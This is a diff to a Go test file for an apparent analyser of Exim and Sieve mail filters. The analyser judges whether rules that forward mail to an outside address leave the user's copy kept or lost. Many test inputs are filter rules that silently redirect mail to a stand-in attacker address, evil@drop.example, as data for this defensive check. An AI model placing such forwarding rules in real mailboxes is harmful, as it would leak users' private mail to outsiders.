@@ -174,25 +174,26 @@ func TestForwardIsJudgedWithTheRulesForTheSameMail(t *testing.T) {
 		fwd + "endif if $h_subject: is zz then finish else " + sam:                           lost,
 		"if not " + x + " then deliver evil@drop.example endif if not " + x + " then " + own: kept,
 		// Only the same condition, letter by letter, proves a copy. Exim keeps none
-		// in the first seven of these.
+		// in the first seven of these. Without the proof the second rule changes
+		// nothing for the forward.
 		all + `if $h_bcc: contains "@" then ` + own: lost,
 		all + `if $h_cc: contains "@" then ` + own:  lost,
 		all + `if $h_from: is "*@*" then ` + own:    lost,
-		"if $h_subject: CONTAINS and then deliver evil@drop.example endif if $h_subject: CONTAINS AND then " + own: lost,
-		"if $h_subject: CONTAINS or then deliver evil@drop.example endif if $h_subject: CONTAINS OR then " + own:   lost,
-		"if $h_x: is \"\xff\" then deliver evil@drop.example endif if $h_x: is \"\xfe\" then " + own:               lost,
-		`if $h_x: is "\377" then deliver evil@drop.example endif if $h_x: is "\376" then ` + own:                   lost,
+		"if $h_subject: CONTAINS and then deliver evil@drop.example endif if $h_subject: CONTAINS AND then " + own: plain,
+		"if $h_subject: CONTAINS or then deliver evil@drop.example endif if $h_subject: CONTAINS OR then " + own:   plain,
+		"if $h_x: is \"\xff\" then deliver evil@drop.example endif if $h_x: is \"\xfe\" then " + own:               plain,
+		`if $h_x: is "\377" then deliver evil@drop.example endif if $h_x: is "\376" then ` + own:                   plain,
 		all + `if $h_from: contains "@" then ` + own:                                                               lost,
 		all + own[:len(own)-len("endif ")]:                                                                         kept,
-		"if (" + x + ") then deliver evil@drop.example endif if " + x + " then " + own:                             lost,
-		"if $h_to: contains y then if $n1 is 0 then deliver evil@drop.example endif endif if $n1 is 0 then " + own: lost,
+		"if (" + x + ") then deliver evil@drop.example endif if " + x + " then " + own:                             plain,
+		"if $h_to: contains y then if $n1 is 0 then deliver evil@drop.example endif endif if $n1 is 0 then " + own: plain,
 		// The copy is not certain.
-		fwd + "endif if " + x + " and first_delivery then " + own:                                                                                lost,
-		fwd + "endif if $h_subject: CONTAINS X then " + own:                                                                                      lost,
-		fwd + `endif if $h_subject: contains "x" then ` + own:                                                                                    lost,
-		"if $n1 is 0 then deliver evil@drop.example add 1 to n1 endif if $n1 is 0 then " + own:                                                   lost,
+		fwd + "endif if " + x + " and first_delivery then " + own:                                                                                plain,
+		fwd + "endif if $h_subject: CONTAINS X then " + own:                                                                                      plain,
+		fwd + `endif if $h_subject: contains "x" then ` + own:                                                                                    plain,
+		"if $n1 is 0 then deliver evil@drop.example add 1 to n1 endif if $n1 is 0 then " + own:                                                   plain,
 		"if delivered or " + x + " then " + own + "deliver sam@example.com if delivered or " + x + " then deliver evil@drop.example endif":       lost,
-		"if $h_to: is y then finish elif " + x + " then deliver evil@drop.example endif if $h_from: is z then finish elif " + x + " then " + own: lost,
+		"if $h_to: is y then finish elif " + x + " then deliver evil@drop.example endif if $h_from: is z then finish elif " + x + " then " + own: plain,
 		// Another rule stops the filter before the copy.
 		fwd + "endif if $h_to: contains y then seen finish endif if " + x + " then " + own: lost,
 		// The second rule never runs for this mail.
@@ -207,6 +208,11 @@ func TestForwardIsJudgedWithTheRulesForTheSameMail(t *testing.T) {
 		fwd + `endif if $h_from: contains "@" then ` + own:                                                                 plain,
 		"if $h_from: contains z and " + x + " then deliver evil@drop.example endif if " + x + " then " + own:               plain,
 		"if " + x + " and first_delivery and " + x + " then deliver evil@drop.example endif if first_delivery then " + own: plain,
+		// A folder rule for much the same mail is no proof of a copy and no harm.
+		"if " + x + " and $h_to: does not contain y then deliver evil@drop.example endif if " + x + " then " + own:     plain,
+		fwd + "endif if " + x + " and $h_to: does not contain y then " + own:                                           plain,
+		"if " + x + " and $h_to: is y then deliver evil@drop.example endif if $h_to: is y and " + x + " then " + own:   plain,
+		"if " + x + " and $h_to: is y then deliver evil@drop.example endif if " + x + "\n and $h_to: is y then " + own: plain,
 		// "and" binds before "or", so the mail need not be from z.
 		"if " + x + " or $h_to: is y and $h_from: is z then deliver evil@drop.example endif if $h_from: is z then " + own: plain,
 		fwd + "endif if $h_from: does not contain example.com then " + own:                                                plain,
@@ -228,14 +234,14 @@ func TestForwardIsJudgedWithTheRulesForTheSameMail(t *testing.T) {
 		`if allof (header :contains "Subject" "x", header :is "To" "y") { redirect "evil@drop.example"; } ` + sx + `keep; }`: plain,
 		`if anyof (header :contains "Subject" "x", header :is "To" "y") { redirect "evil@drop.example"; } ` + sx + `keep; }`: plain,
 		sieve + sx + `redirect "sam@example.com"; }`:                                                                                      lost,
-		sieve + `if header :contains "Subject" "X" { keep; }`:                                                                             lost,
+		sieve + `if header :contains "Subject" "X" { keep; }`:                                                                             plain,
 		sieve + `if header :contains "Subject" "y" { keep; }`:                                                                             plain,
 		`redirect "evil@drop.example"; keep;`:                                                                                             kept,
 		`redirect "evil@drop.example"; if header :contains "Bcc" "@" { keep; }`:                                                           lost,
-		sieve + `if header :contains "Subject" "${hex:78}" { keep; }`:                                                                     lost,
-		"if header :contains \"Subject\" \"\xff\" { redirect \"evil@drop.example\"; } if header :contains \"Subject\" \"\xfe\" { keep; }": lost,
-		`if hasflag "x" { redirect "evil@drop.example"; } if hasflag "x" { keep; }`:                                                       lost,
-		`if header :contains "Subject" "${v}" { redirect "evil@drop.example"; } if header :contains "Subject" "${v}" { keep; }`:           lost,
+		sieve + `if header :contains "Subject" "${hex:78}" { keep; }`:                                                                     plain,
+		"if header :contains \"Subject\" \"\xff\" { redirect \"evil@drop.example\"; } if header :contains \"Subject\" \"\xfe\" { keep; }": plain,
+		`if hasflag "x" { redirect "evil@drop.example"; } if hasflag "x" { keep; }`:                                                       plain,
+		`if header :contains "Subject" "${v}" { redirect "evil@drop.example"; } if header :contains "Subject" "${v}" { keep; }`:           plain,
 	} {
 		rules, err := parseSieveFilter(script)
 		if err != nil {
